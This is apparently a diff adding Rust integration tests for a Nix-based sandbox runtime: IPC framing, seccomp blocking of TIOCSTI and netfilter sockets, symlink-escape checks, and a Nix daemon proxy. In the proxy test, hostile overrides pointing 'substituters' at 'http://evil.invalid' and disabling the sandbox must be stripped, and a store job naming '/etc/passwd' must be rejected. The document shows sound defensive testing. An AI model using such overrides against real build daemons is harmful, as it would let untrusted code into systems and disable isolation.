@@ -1,0 +1,1072 @@
+//! Integration tests for `aos-sandbox` runtime primitives, seccomp filter,
+//! NAR serialization, audit logging, and the `aos-sbx-init` event loop.
+
+#![allow(clippy::expect_used, clippy::unwrap_used)]
+
+use std::ffi::CString;
+use std::fs;
+use std::io::{Cursor, Read, Write};
+use std::os::fd::{AsFd, AsRawFd, FromRawFd, OwnedFd};
+use std::os::unix::fs::PermissionsExt;
+use std::os::unix::net::{UnixDatagram, UnixStream};
+use std::path::Path;
+
+use aos_sandbox::audit::write_audit;
+use aos_sandbox::init_engine::run_init_with_config;
+use aos_sandbox::ipc::{FrameError, read_json_frame, write_json_frame};
+use aos_sandbox::nar::{read_str, write_nar};
+use aos_sandbox::state::load_host_policy;
+use aos_sandbox::sys::{
+    create_pipe, install_init_seccomp_filter, recv_msg_with_fds, send_msg_with_fds,
+};
+use aos_sandbox_core::authz::Response;
+use aos_sandbox_core::init_proto::Reply;
+use aos_sandbox_core::report::{AuditRecord, MESSAGE_ID};
+use aos_sandbox_core::wire::{MAX_FRAME, WireResult};
+use serde_json::{Value, json};
+use tempfile::tempdir;
+
+#[test]
+fn ipc_frame_roundtrip_and_size_limit() {
+    let (mut tx, mut rx) = UnixStream::pair().expect("unix stream pair");
+    let msg = json!({"version": 1, "op": "list", "all": true});
+    write_json_frame(&mut tx, &msg).expect("write frame");
+
+    let parsed = read_json_frame(&mut rx).expect("read frame");
+    assert_eq!(parsed, msg);
+
+    drop(tx);
+    assert!(matches!(read_json_frame(&mut rx), Err(FrameError::Eof)));
+
+    // Frame exceeding MAX_FRAME must fail closed without allocating.
+    let (mut tx2, mut rx2) = UnixStream::pair().expect("unix stream pair");
+    let huge_len = u32::try_from(MAX_FRAME + 1).expect("fits u32");
+    tx2.write_all(&huge_len.to_be_bytes())
+        .expect("write header");
+    drop(tx2);
+    assert!(matches!(
+        read_json_frame(&mut rx2),
+        Err(FrameError::TooLarge(_))
+    ));
+}
+
+#[test]
+fn nar_serializer_produces_canonical_header_and_sorted_entries() {
+    let src = tempdir().expect("src tempdir");
+
+    fs::write(src.path().join("z.txt"), b"last\n").expect("write z");
+    let script = src.path().join("a.sh");
+    fs::write(&script, b"#!/bin/sh\necho ok\n").expect("write a");
+    fs::set_permissions(&script, fs::Permissions::from_mode(0o755)).expect("chmod");
+    std::os::unix::fs::symlink("z.txt", src.path().join("m.link")).expect("symlink");
+
+    let mut archive = Vec::new();
+    write_nar(src.path(), &mut archive).expect("pack nar");
+
+    let mut cur = Cursor::new(&archive);
+    assert_eq!(read_str(&mut cur, 64).expect("magic"), b"nix-archive-1");
+    assert_eq!(read_str(&mut cur, 64).expect("open"), b"(");
+    assert_eq!(read_str(&mut cur, 64).expect("type"), b"type");
+    assert_eq!(read_str(&mut cur, 64).expect("directory"), b"directory");
+
+    // Entries must appear in lexicographic byte order: a.sh, m.link, z.txt.
+    assert_eq!(read_str(&mut cur, 64).expect("entry 1"), b"entry");
+    assert_eq!(read_str(&mut cur, 64).expect("open 1"), b"(");
+    assert_eq!(read_str(&mut cur, 64).expect("name 1"), b"name");
+    assert_eq!(read_str(&mut cur, 64).expect("a.sh"), b"a.sh");
+}
+
+#[test]
+fn audit_logger_emits_datagram_and_fails_closed_when_stopped() {
+    let dir = tempdir().expect("audit tempdir");
+    let sock_path = dir.path().join("audit.sock");
+
+    let record = AuditRecord {
+        verb: "start".to_string(),
+        sandbox: Some(42),
+        peer_uid: 1000,
+        peer_pid: 4321,
+        result: WireResult::Decided(Response::Ok),
+        created: None,
+        detail: Some("slot=0".to_string()),
+    };
+
+    // Missing socket must fail closed.
+    assert!(write_audit(&sock_path, &record).is_err());
+
+    let receiver = UnixDatagram::bind(&sock_path).expect("bind receiver");
+    write_audit(&sock_path, &record).expect("emit audit datagram");
+
+    let mut buf = [0u8; 4096];
+    let n = receiver.recv(&mut buf).expect("recv datagram");
+    let text = String::from_utf8(buf[..n].to_vec()).expect("utf8");
+    assert!(
+        text.contains(&format!("MESSAGE_ID={MESSAGE_ID}\n")),
+        "{text}"
+    );
+    assert!(text.contains("AOS_SANDBOX=42\n"), "{text}");
+    assert!(text.contains("AOS_OP=start\n"), "{text}");
+    assert!(text.contains("AOS_PEER_UID=1000\n"), "{text}");
+    assert!(text.contains("AOS_RESULT=ok\n"), "{text}");
+}
+
+#[test]
+fn load_host_policy_rejects_untrusted_permissions() {
+    let dir = tempdir().expect("policy tempdir");
+    let policy_file = dir.path().join("policy.json");
+    fs::write(&policy_file, b"{}").expect("write policy");
+    fs::set_permissions(&policy_file, fs::Permissions::from_mode(0o664)).expect("chmod");
+
+    let err =
+        load_host_policy(Some(&policy_file)).expect_err("non-root or group-writable rejected");
+    assert_eq!(err.kind(), std::io::ErrorKind::PermissionDenied);
+}
+
+#[test]
+fn seccomp_filter_blocks_netlink_netfilter_and_tiocsti() {
+    // Run inside a forked child so the seccomp filter does not persist in the test runner.
+    let (r, w) = create_pipe().expect("pipe");
+    // SAFETY: Forking a single-purpose probe child that exits via `_exit`.
+    let pid = unsafe { libc::fork() };
+    assert!(pid >= 0, "fork failed");
+
+    if pid == 0 {
+        drop(r);
+        let mut status_code: i32 = 0;
+
+        if install_init_seccomp_filter().is_err() {
+            status_code = 10;
+        } else {
+            // 1. PR_GET_NO_NEW_PRIVS must be 1.
+            // SAFETY: Querying process attribute.
+            let nnp = unsafe { libc::prctl(libc::PR_GET_NO_NEW_PRIVS, 0, 0, 0, 0) };
+            if nnp != 1 {
+                status_code = 11;
+            }
+
+            // 2. socket(AF_NETLINK, SOCK_RAW, NETLINK_NETFILTER) -> EPERM.
+            // SAFETY: Probing seccomp-blocked netlink protocol.
+            let nl =
+                unsafe { libc::socket(libc::AF_NETLINK, libc::SOCK_RAW, libc::NETLINK_NETFILTER) };
+            let nl_err = std::io::Error::last_os_error().raw_os_error().unwrap_or(0);
+            if status_code == 0 && (nl >= 0 || nl_err != libc::EPERM) {
+                status_code = 12;
+            }
+
+            // 3. ioctl(-1, TIOCSTI, &b) -> EPERM (blocked before fd lookup).
+            let mut ch: u8 = b'x';
+            // SAFETY: Probing seccomp-blocked TIOCSTI ioctl.
+            let tioc = unsafe { libc::ioctl(-1, libc::TIOCSTI as libc::Ioctl, &raw mut ch) };
+            let tioc_err = std::io::Error::last_os_error().raw_os_error().unwrap_or(0);
+            if status_code == 0 && (tioc >= 0 || tioc_err != libc::EPERM) {
+                status_code = 13;
+            }
+
+            // 4. Regular AF_UNIX socket must still succeed.
+            // SAFETY: Probing allowed AF_UNIX socket creation.
+            let unix_fd = unsafe { libc::socket(libc::AF_UNIX, libc::SOCK_STREAM, 0) };
+            if status_code == 0 && unix_fd < 0 {
+                status_code = 15;
+            } else if unix_fd >= 0 {
+                // SAFETY: Closing probe socket.
+                unsafe { libc::close(unix_fd) };
+            }
+        }
+
+        let byte = [u8::try_from(status_code).unwrap_or(99)];
+        // SAFETY: Writing single status byte to parent pipe.
+        let _ = unsafe { libc::write(w.as_raw_fd(), byte.as_ptr().cast(), 1) };
+        // SAFETY: Immediate child exit without destructors.
+        unsafe { libc::_exit(status_code) };
+    }
+
+    drop(w);
+    let mut byte = [255u8];
+    let mut file = std::fs::File::from(r);
+    let _ = file.read(&mut byte);
+
+    let mut wstatus: libc::c_int = 0;
+    // SAFETY: Reaping probe child.
+    unsafe { libc::waitpid(pid, &raw mut wstatus, 0) };
+    assert_eq!(byte[0], 0, "seccomp probe failed with code {}", byte[0]);
+}
+
+fn bind_seqpacket_listener(path: &Path) -> OwnedFd {
+    // SAFETY: Standard AF_UNIX SOCK_SEQPACKET bind + listen.
+    unsafe {
+        let fd = libc::socket(libc::AF_UNIX, libc::SOCK_SEQPACKET | libc::SOCK_CLOEXEC, 0);
+        assert!(fd >= 0, "socket failed");
+        let mut addr: libc::sockaddr_un = std::mem::zeroed();
+        addr.sun_family = libc::AF_UNIX as libc::sa_family_t;
+        let c_path = CString::new(path.to_string_lossy().as_bytes()).expect("cstr");
+        let bytes = c_path.as_bytes_with_nul();
+        for (i, &b) in bytes.iter().enumerate() {
+            addr.sun_path[i] = b as libc::c_char;
+        }
+        let len = std::mem::offset_of!(libc::sockaddr_un, sun_path) + bytes.len();
+        assert_eq!(
+            libc::bind(fd, (&raw const addr).cast(), len as libc::socklen_t),
+            0,
+            "bind failed: {}",
+            std::io::Error::last_os_error()
+        );
+        assert_eq!(libc::listen(fd, 16), 0, "listen failed");
+        OwnedFd::from_raw_fd(fd)
+    }
+}
+
+fn connect_seqpacket(path: &Path) -> OwnedFd {
+    // SAFETY: Standard AF_UNIX SOCK_SEQPACKET connect.
+    unsafe {
+        let fd = libc::socket(libc::AF_UNIX, libc::SOCK_SEQPACKET | libc::SOCK_CLOEXEC, 0);
+        assert!(fd >= 0, "socket failed");
+        let mut addr: libc::sockaddr_un = std::mem::zeroed();
+        addr.sun_family = libc::AF_UNIX as libc::sa_family_t;
+        let c_path = CString::new(path.to_string_lossy().as_bytes()).expect("cstr");
+        let bytes = c_path.as_bytes_with_nul();
+        for (i, &b) in bytes.iter().enumerate() {
+            addr.sun_path[i] = b as libc::c_char;
+        }
+        let len = std::mem::offset_of!(libc::sockaddr_un, sun_path) + bytes.len();
+        assert_eq!(
+            libc::connect(fd, (&raw const addr).cast(), len as libc::socklen_t),
+            0,
+            "connect failed: {}",
+            std::io::Error::last_os_error()
+        );
+        OwnedFd::from_raw_fd(fd)
+    }
+}
+
+fn read_all_fd(fd: OwnedFd) -> Vec<u8> {
+    let mut file = std::fs::File::from(fd);
+    let mut out = Vec::new();
+    let _ = file.read_to_end(&mut out);
+    out
+}
+
+fn find_test_shell() -> String {
+    if let Some(path_var) = std::env::var_os("PATH") {
+        for dir in std::env::split_paths(&path_var) {
+            for candidate in ["bash", "sh"] {
+                let full = dir.join(candidate);
+                if full.is_file() {
+                    return full.to_string_lossy().into_owned();
+                }
+            }
+        }
+    }
+    "/bin/sh".to_string()
+}
+
+#[test]
+fn init_engine_attached_pty_and_detached_job_lifecycle() {
+    let dir = tempdir().expect("init tempdir");
+    let sock_path = dir.path().join("exec.sock");
+    let jobs_dir = dir.path().join("jobs");
+    let listener = bind_seqpacket_listener(&sock_path);
+
+    let shell = find_test_shell();
+
+    // SAFETY: Querying current effective UID/GID.
+    let uid = unsafe { libc::geteuid() };
+    // SAFETY: Querying current effective GID.
+    let gid = unsafe { libc::getegid() };
+
+    // SAFETY: Forking child to run `run_init_with_config` event loop.
+    let init_pid = unsafe { libc::fork() };
+    assert!(init_pid >= 0, "fork failed");
+
+    if init_pid == 0 {
+        let rc = match run_init_with_config(listener.as_raw_fd(), &jobs_dir, false) {
+            Ok(()) => 0,
+            Err(_) => 1,
+        };
+        // SAFETY: Child exit without running parent destructors.
+        unsafe { libc::_exit(rc) };
+    }
+    drop(listener);
+
+    // 1. Attached pipe execution (stdin -> stdout, stderr, env, exit code).
+    {
+        let conn = connect_seqpacket(&sock_path);
+        let (in_r, in_w) = create_pipe().expect("in pipe");
+        let (out_r, out_w) = create_pipe().expect("out pipe");
+        let (err_r, err_w) = create_pipe().expect("err pipe");
+
+        let req = serde_json::to_vec(&json!({
+            "do": "spawn",
+            "argv": [shell, "-c", "read line; echo \"out:$line:$MYVAR\"; echo \"err:boom\" >&2; exit 7"],
+            "env": [{"name": "MYVAR", "value": "hello"}],
+            "cwd": "/",
+            "uid": uid,
+            "gid": gid,
+            "tty": false,
+            "detach": false,
+        }))
+        .expect("json");
+        send_msg_with_fds(
+            conn.as_fd(),
+            &req,
+            &[in_r.as_raw_fd(), out_w.as_raw_fd(), err_w.as_raw_fd()],
+        )
+        .expect("send spawn");
+        drop(in_r);
+        drop(out_w);
+        drop(err_w);
+
+        let mut in_file = std::fs::File::from(in_w);
+        in_file.write_all(b"ping\n").expect("write stdin");
+        drop(in_file);
+
+        let mut rbuf = [0u8; 16];
+        let (rn1, _) = recv_msg_with_fds(conn.as_fd(), &mut rbuf, 0).expect("recv started");
+        assert_eq!(Reply::decode(&rbuf[..rn1]), Some(Reply::Started(0)));
+        let (rn2, _) = recv_msg_with_fds(conn.as_fd(), &mut rbuf, 0).expect("recv exited");
+        assert_eq!(Reply::decode(&rbuf[..rn2]), Some(Reply::Exited(7)));
+        assert_eq!(
+            String::from_utf8_lossy(&read_all_fd(out_r)),
+            "out:ping:hello\n"
+        );
+        assert_eq!(String::from_utf8_lossy(&read_all_fd(err_r)), "err:boom\n");
+    }
+
+    // 2. Attached PTY execution (`tty: true`): receives master FD + Started(0), echoes output.
+    {
+        let conn = connect_seqpacket(&sock_path);
+        let req = serde_json::to_vec(&json!({
+            "do": "spawn",
+            "argv": [shell, "-c", "printf pty-ok"],
+            "env": [],
+            "cwd": "/",
+            "uid": uid,
+            "gid": gid,
+            "tty": true,
+            "detach": false,
+            "rows": 24,
+            "cols": 80,
+        }))
+        .expect("json");
+        send_msg_with_fds(conn.as_fd(), &req, &[]).expect("send pty spawn");
+
+        let mut rbuf = [0u8; 16];
+        let (rn, fds) = recv_msg_with_fds(conn.as_fd(), &mut rbuf, 1).expect("recv pty fd");
+        assert_eq!(Reply::decode(&rbuf[..rn]), Some(Reply::Started(0)));
+        assert_eq!(fds.len(), 1);
+        let pty_master = fds.into_iter().next().expect("master fd");
+
+        let (rn2, _) = recv_msg_with_fds(conn.as_fd(), &mut rbuf, 0).expect("recv pty exit");
+        assert_eq!(Reply::decode(&rbuf[..rn2]), Some(Reply::Exited(0)));
+
+        let pty_out = read_all_fd(pty_master);
+        assert!(
+            String::from_utf8_lossy(&pty_out).contains("pty-ok"),
+            "unexpected pty output: {:?}",
+            String::from_utf8_lossy(&pty_out)
+        );
+    }
+
+    // 3. Detached job with strict capture limit (10 bytes) -> wait -> list -> logs.
+    let job_id: u16;
+    {
+        let conn = connect_seqpacket(&sock_path);
+        let req = serde_json::to_vec(&json!({
+            "do": "spawn",
+            "argv": [shell, "-c", "printf '0123456789ABCDEF'"],
+            "env": [],
+            "cwd": "/",
+            "uid": uid,
+            "gid": gid,
+            "tty": false,
+            "detach": true,
+            "limit": 10,
+        }))
+        .expect("json");
+        send_msg_with_fds(conn.as_fd(), &req, &[]).expect("send detach");
+        let mut rbuf = [0u8; 16];
+        let (rn, _) = recv_msg_with_fds(conn.as_fd(), &mut rbuf, 0).expect("recv job id");
+        match Reply::decode(&rbuf[..rn]) {
+            Some(Reply::Started(id)) => job_id = id,
+            other => panic!("expected Started(job_id), got {other:?}"),
+        }
+    }
+
+    // Wait for detached job completion.
+    {
+        let conn = connect_seqpacket(&sock_path);
+        let req = serde_json::to_vec(&json!({"do": "wait", "job": job_id})).expect("json");
+        send_msg_with_fds(conn.as_fd(), &req, &[]).expect("send wait");
+        let mut rbuf = [0u8; 16];
+        let (rn, _) = recv_msg_with_fds(conn.as_fd(), &mut rbuf, 0).expect("recv wait");
+        assert_eq!(Reply::decode(&rbuf[..rn]), Some(Reply::Exited(0)));
+    }
+
+    // Verify captured + dropped == written via `jobs` listing.
+    {
+        let conn = connect_seqpacket(&sock_path);
+        let (out_r, out_w) = create_pipe().expect("jobs pipe");
+        let req = serde_json::to_vec(&json!({"do": "jobs"})).expect("json");
+        send_msg_with_fds(conn.as_fd(), &req, &[out_w.as_raw_fd()]).expect("send jobs");
+        drop(out_w);
+        let mut rbuf = [0u8; 16];
+        let (rn, _) = recv_msg_with_fds(conn.as_fd(), &mut rbuf, 0).expect("recv jobs");
+        assert_eq!(Reply::decode(&rbuf[..rn]), Some(Reply::Exited(0)));
+        let list: Value = serde_json::from_slice(&read_all_fd(out_r)).expect("jobs json");
+        let entry = &list[0];
+        assert_eq!(entry["id"].as_u64(), Some(u64::from(job_id)));
+        assert_eq!(entry["captured"].as_u64(), Some(10));
+        assert_eq!(entry["dropped"].as_u64(), Some(6));
+        assert_eq!(entry["written"].as_u64(), Some(16));
+    }
+
+    // Verify `logs` streams exactly the 10 captured bytes.
+    {
+        let conn = connect_seqpacket(&sock_path);
+        let (out_r, out_w) = create_pipe().expect("logs pipe");
+        let req = serde_json::to_vec(&json!({"do": "logs", "job": job_id, "follow": false}))
+            .expect("json");
+        send_msg_with_fds(conn.as_fd(), &req, &[out_w.as_raw_fd()]).expect("send logs");
+        drop(out_w);
+        let mut rbuf = [0u8; 16];
+        let (rn, _) = recv_msg_with_fds(conn.as_fd(), &mut rbuf, 0).expect("recv logs");
+        assert_eq!(Reply::decode(&rbuf[..rn]), Some(Reply::Exited(0)));
+        assert_eq!(String::from_utf8_lossy(&read_all_fd(out_r)), "0123456789");
+    }
+
+    // Stop init_engine cleanly with SIGTERM.
+    // SAFETY: Terminating our test child process.
+    unsafe {
+        libc::kill(init_pid, libc::SIGTERM);
+        let mut wstatus: libc::c_int = 0;
+        libc::waitpid(init_pid, &raw mut wstatus, 0);
+        assert!(libc::WIFEXITED(wstatus) && libc::WEXITSTATUS(wstatus) == 0);
+    }
+}
+
+#[test]
+fn existing_dir_lock_does_not_create_missing_directories() {
+    let tmp = tempdir().expect("tempdir");
+    let base = tmp.path();
+    let missing_lock = base.join("nonexistent-sandbox/lock");
+
+    let locked = aos_sandbox::sys::FileLock::lock_existing_dir_exclusive(&missing_lock)
+        .expect("lock_existing_dir_exclusive succeeds with None");
+    assert!(locked.is_none());
+    assert!(
+        !missing_lock.parent().expect("parent").exists(),
+        "must not create nonexistent sandbox directory before authorization"
+    );
+
+    let existing_dir = base.join("existing-sandbox");
+    fs::create_dir_all(&existing_dir).expect("mkdir");
+    let existing_lock = existing_dir.join("lock");
+    let locked = aos_sandbox::sys::FileLock::lock_existing_dir_exclusive(&existing_lock)
+        .expect("lock_existing_dir_exclusive succeeds on existing dir");
+    assert!(locked.is_some());
+    assert!(existing_lock.exists());
+}
+
+#[test]
+fn openat2_beneath_blocks_symlink_escape_outside_root() {
+    let tmp = tempdir().expect("tempdir");
+    let base = tmp.path();
+    let allowed = base.join("allowed");
+    let outside = base.join("outside.txt");
+    fs::create_dir_all(&allowed).expect("mkdir allowed");
+    fs::write(&outside, b"secret-outside").expect("write outside");
+    fs::write(allowed.join("inside.txt"), b"inside-ok").expect("write inside");
+    std::os::unix::fs::symlink(&outside, allowed.join("escape")).expect("symlink escape");
+
+    // In-root file succeeds.
+    let ok = aos_sandbox::sys::openat2_beneath(&allowed, "inside.txt", libc::O_RDONLY as u64);
+    assert!(ok.is_ok(), "in-root file must open");
+
+    // Symlink escaping allowed root must fail with EXDEV.
+    let escaped = aos_sandbox::sys::openat2_beneath(&allowed, "escape", libc::O_RDONLY as u64);
+    assert!(escaped.is_err(), "symlink escaping allowed root must fail");
+}
+
+#[test]
+fn detect_residue_reports_lingering_publish_units() {
+    let units = vec![
+        "aos-sandbox-999999-pub-0.socket".to_string(),
+        "aos-sandbox-999999-pub-0.service".to_string(),
+    ];
+    let residue = aos_sandbox::state::detect_residue_with_units(999999, &units);
+    assert!(residue.contains(&aos_sandbox_core::report::Residue::Publish));
+}
+
+#[test]
+fn net_helper_job_validation_and_script_formatting() {
+    use aos_sandbox::net_helper::{
+        format_nft_script, is_conntrack_empty_error, parse_net_down_job, parse_net_rules_job,
+        parse_net_up_job,
+    };
+
+    let up_json = json!({
+        "address": "10.200.0.2",
+        "gateway": "10.200.0.1",
+        "script": ["add table inet aos_sbx", "add chain inet aos_sbx e_1"],
+    });
+    let up = parse_net_up_job(&up_json).expect("valid up job");
+    assert_eq!(up.address, "10.200.0.2");
+    assert_eq!(up.gateway, "10.200.0.1");
+    assert_eq!(
+        format_nft_script(&up.script),
+        "add table inet aos_sbx\nadd chain inet aos_sbx e_1\n"
+    );
+
+    assert_eq!(
+        parse_net_up_job(&json!({"address": "bad", "gateway": "10.200.0.1", "script": ["x"]}))
+            .unwrap_err()
+            .0,
+        2
+    );
+    assert_eq!(
+        parse_net_up_job(&json!({"address": "10.200.0.2", "gateway": "10.200.0.1", "script": []}))
+            .unwrap_err()
+            .0,
+        2
+    );
+
+    let rules = parse_net_rules_job(&json!({
+        "address": "10.200.0.2",
+        "script": ["flush chain inet aos_sbx e_1"],
+    }))
+    .expect("valid rules job");
+    assert_eq!(rules.address, "10.200.0.2");
+
+    let empty_down = parse_net_down_job(&json!({})).expect("orphan down job");
+    assert_eq!(empty_down.address, None);
+    assert!(empty_down.script.is_empty());
+
+    let full_down = parse_net_down_job(&json!({
+        "address": "10.200.0.2",
+        "script": ["delete chain inet aos_sbx e_1"],
+    }))
+    .expect("full down job");
+    assert_eq!(full_down.address.as_deref(), Some("10.200.0.2"));
+    assert_eq!(full_down.script.len(), 1);
+
+    assert!(is_conntrack_empty_error(
+        "conntrack v1.4.8 (conntrack-tools): 0 flow entries have been deleted.\n"
+    ));
+    assert!(!is_conntrack_empty_error("permission denied"));
+}
+
+#[test]
+fn store_helper_job_parsing_and_mountinfo_scanning() {
+    use aos_sandbox::store_helper::{
+        parse_mounted_store_paths, parse_store_sync_job, root_link_name,
+    };
+    use std::path::Path;
+
+    let valid = json!({
+        "mode": "closure",
+        "desired": ["/nix/store/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa-jq-1.7"],
+        "init": "/nix/store/bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb-aos-sbx-init-0.1.0",
+        "base": "/nix/store/cccccccccccccccccccccccccccccccc-aos-sandbox-base-image-0.1.0",
+    });
+    let parsed = parse_store_sync_job(&valid).expect("valid store job");
+    assert_eq!(parsed.desired.len(), 1);
+    assert_eq!(
+        root_link_name(&parsed.desired[0]).expect("link name"),
+        "r-aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa-jq-1.7"
+    );
+
+    assert_eq!(
+        parse_store_sync_job(&json!({"mode": "closure", "desired": ["/etc/passwd"]}))
+            .unwrap_err()
+            .0,
+        2
+    );
+
+    let mountinfo = concat!(
+        "10 1 0:1 / /run/aos-sandbox/7/store rw,shared - tmpfs tmpfs rw\n",
+        "11 10 0:2 / /run/aos-sandbox/7/store/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa-jq-1.7 ro - ext4 /dev/vda ro\n",
+        "12 10 0:2 / /run/aos-sandbox/7/store/bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb-aos-sbx-init-0.1.0 ro - ext4 /dev/vda ro\n",
+        "13 11 0:2 / /run/aos-sandbox/7/store/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa-jq-1.7/nested ro - ext4 /dev/vda ro\n",
+    );
+    let mounted = parse_mounted_store_paths(
+        mountinfo,
+        Path::new("/run/aos-sandbox/7/store"),
+        Some("bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb-aos-sbx-init-0.1.0"),
+    );
+    assert_eq!(
+        mounted,
+        vec!["/nix/store/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa-jq-1.7".to_string()]
+    );
+}
+
+#[test]
+fn nix_proxy_sanitizes_set_options_syncs_realizations_and_refuses_admin_ops() {
+    use aos_sandbox::nix_proxy_server::{
+        MAX_PROTOCOL_VERSION, STDERR_ERROR, STDERR_LAST, WORKER_MAGIC_1, WORKER_MAGIC_2,
+        read_string, read_u64, serve_listener, write_string, write_string_list, write_u64,
+    };
+    use std::os::unix::net::{UnixListener, UnixStream};
+    use std::sync::{Arc, Mutex};
+    use std::thread;
+
+    let dir = tempdir().expect("nixproxy tempdir");
+    let upstream_path = dir.path().join("upstream.sock");
+    let proxy_path = dir.path().join("proxy.sock");
+
+    let upstream_listener = UnixListener::bind(&upstream_path).expect("bind upstream");
+    let proxy_listener = UnixListener::bind(&proxy_path).expect("bind proxy");
+
+    let upstream_seen_ops: Arc<Mutex<Vec<u64>>> = Arc::new(Mutex::new(Vec::new()));
+    let upstream_seen_overrides: Arc<Mutex<Option<u64>>> = Arc::new(Mutex::new(None));
+    let synced_paths: Arc<Mutex<Vec<String>>> = Arc::new(Mutex::new(Vec::new()));
+
+    // Mock Nix 2.24.12 (protocol 1.37) upstream daemon.
+    let seen_ops_srv = Arc::clone(&upstream_seen_ops);
+    let seen_ov_srv = Arc::clone(&upstream_seen_overrides);
+    let upstream_thread = thread::spawn(move || {
+        let (mut s, _) = upstream_listener.accept().expect("accept upstream");
+        assert_eq!(read_u64(&mut s).expect("magic1"), WORKER_MAGIC_1);
+        write_u64(&mut s, WORKER_MAGIC_2).expect("magic2");
+        write_u64(&mut s, MAX_PROTOCOL_VERSION).expect("server ver");
+        let _cver = read_u64(&mut s).expect("client ver");
+        let have_aff = read_u64(&mut s).expect("have_aff");
+        assert_eq!(have_aff, 0);
+        let _reserve = read_u64(&mut s).expect("reserve");
+        write_string(&mut s, "2.24.12").expect("daemon ver");
+        write_u64(&mut s, 2).expect("untrusted");
+        write_u64(&mut s, STDERR_LAST).expect("handshake last");
+
+        while let Ok(op) = read_u64(&mut s) {
+            seen_ops_srv.lock().expect("lock ops").push(op);
+            match op {
+                19 => {
+                    for _ in 0..12 {
+                        let _ = read_u64(&mut s).expect("opt");
+                    }
+                    let ov_count = read_u64(&mut s).expect("overrides count");
+                    *seen_ov_srv.lock().expect("lock ov") = Some(ov_count);
+                    write_u64(&mut s, STDERR_LAST).expect("opt last");
+                }
+                1 => {
+                    let path = read_string(&mut s).expect("query path");
+                    write_u64(&mut s, STDERR_LAST).expect("q last");
+                    write_u64(&mut s, u64::from(path.ends_with("-hello"))).expect("q res");
+                }
+                8 => {
+                    let _suffix = read_string(&mut s).expect("suffix");
+                    let _contents = read_string(&mut s).expect("contents");
+                    let _refs_count = read_u64(&mut s).expect("refs count");
+                    write_u64(&mut s, STDERR_LAST).expect("addtext last");
+                    write_string(&mut s, "/nix/store/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa-hello")
+                        .expect("addtext path");
+                }
+                other => panic!("unexpected op {other} reached upstream daemon!"),
+            }
+        }
+    });
+
+    // Launch proxy with sync callback.
+    let synced_cb = Arc::clone(&synced_paths);
+    let up_clone = upstream_path.clone();
+    thread::spawn(move || {
+        serve_listener(
+            proxy_listener,
+            up_clone,
+            Some(Arc::new(move |paths: &[String]| {
+                synced_cb
+                    .lock()
+                    .expect("lock sync")
+                    .extend(paths.iter().cloned());
+                Ok(())
+            })),
+        );
+    });
+
+    // Connect client to proxy.
+    let mut c = UnixStream::connect(&proxy_path).expect("connect proxy");
+    write_u64(&mut c, WORKER_MAGIC_1).expect("c magic1");
+    assert_eq!(read_u64(&mut c).expect("c magic2"), WORKER_MAGIC_2);
+    assert_eq!(read_u64(&mut c).expect("c sver"), MAX_PROTOCOL_VERSION);
+    write_u64(&mut c, MAX_PROTOCOL_VERSION).expect("c cver");
+    write_u64(&mut c, 0).expect("c no aff");
+    write_u64(&mut c, 0).expect("c reserve");
+    assert_eq!(read_string(&mut c).expect("c daemon ver"), "2.24.12");
+    assert_eq!(read_u64(&mut c).expect("c trusted"), 2);
+    assert_eq!(read_u64(&mut c).expect("c hs last"), STDERR_LAST);
+
+    // 1. SetOptions with untrusted overrides -> must be stripped to 0 upstream.
+    write_u64(&mut c, 19).expect("op 19");
+    for _ in 0..12 {
+        write_u64(&mut c, 0).expect("opt");
+    }
+    write_u64(&mut c, 2).expect("2 overrides");
+    write_string(&mut c, "substituters").expect("k1");
+    write_string(&mut c, "http://evil.invalid").expect("v1");
+    write_string(&mut c, "sandbox").expect("k2");
+    write_string(&mut c, "false").expect("v2");
+    assert_eq!(read_u64(&mut c).expect("setopts last"), STDERR_LAST);
+    assert_eq!(*upstream_seen_overrides.lock().expect("ov"), Some(0));
+
+    // 2. Query op (IsValidPath).
+    write_u64(&mut c, 1).expect("op 1");
+    write_string(&mut c, "/nix/store/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa-hello").expect("p");
+    assert_eq!(read_u64(&mut c).expect("q last"), STDERR_LAST);
+    assert_eq!(read_u64(&mut c).expect("q valid"), 1);
+
+    // 3. Realize op (AddTextToStore) -> must invoke sync_cb BEFORE returning STDERR_LAST.
+    write_u64(&mut c, 8).expect("op 8");
+    write_string(&mut c, "hello").expect("suffix");
+    write_string(&mut c, "payload").expect("contents");
+    write_string_list(&mut c, &[]).expect("refs");
+    assert_eq!(read_u64(&mut c).expect("r last"), STDERR_LAST);
+    let realized = read_string(&mut c).expect("r path");
+    assert_eq!(
+        realized,
+        "/nix/store/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa-hello"
+    );
+    assert_eq!(
+        *synced_paths.lock().expect("synced"),
+        vec!["/nix/store/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa-hello".to_string()]
+    );
+
+    // 4. Refused admin op (CollectGarbage = 20) -> STDERR_ERROR, never reaches upstream!
+    write_u64(&mut c, 20).expect("op 20");
+    assert_eq!(read_u64(&mut c).expect("refuse err tag"), STDERR_ERROR);
+    let _err_type = read_string(&mut c).expect("err type");
+    let _err_lvl = read_u64(&mut c).expect("err lvl");
+    let _err_name = read_string(&mut c).expect("err name");
+    let err_msg = read_string(&mut c).expect("err msg");
+    assert!(
+        err_msg.contains("not permitted"),
+        "unexpected err: {err_msg}"
+    );
+    drop(c);
+
+    upstream_thread.join().expect("upstream exit cleanly");
+    assert_eq!(*upstream_seen_ops.lock().expect("ops"), vec![19, 1, 8]);
+}
+
+#[test]
+fn tree_helper_nar_seed_and_sanitized_export() {
+    use aos_sandbox::nar::write_nar;
+    use aos_sandbox::tree_helper::{
+        export_sanitized_tree, parse_relative_subpath, unpack_nar_into_dir,
+    };
+    use std::ffi::CString;
+    use std::os::unix::ffi::OsStrExt;
+    use std::os::unix::fs::{MetadataExt, PermissionsExt};
+
+    let dir = tempdir().expect("tree tempdir");
+    let src_dir = dir.path().join("src");
+    let work_dir = dir.path().join("work");
+    let export_dir = dir.path().join("export");
+
+    std::fs::create_dir_all(src_dir.join("sub")).expect("mkdir src/sub");
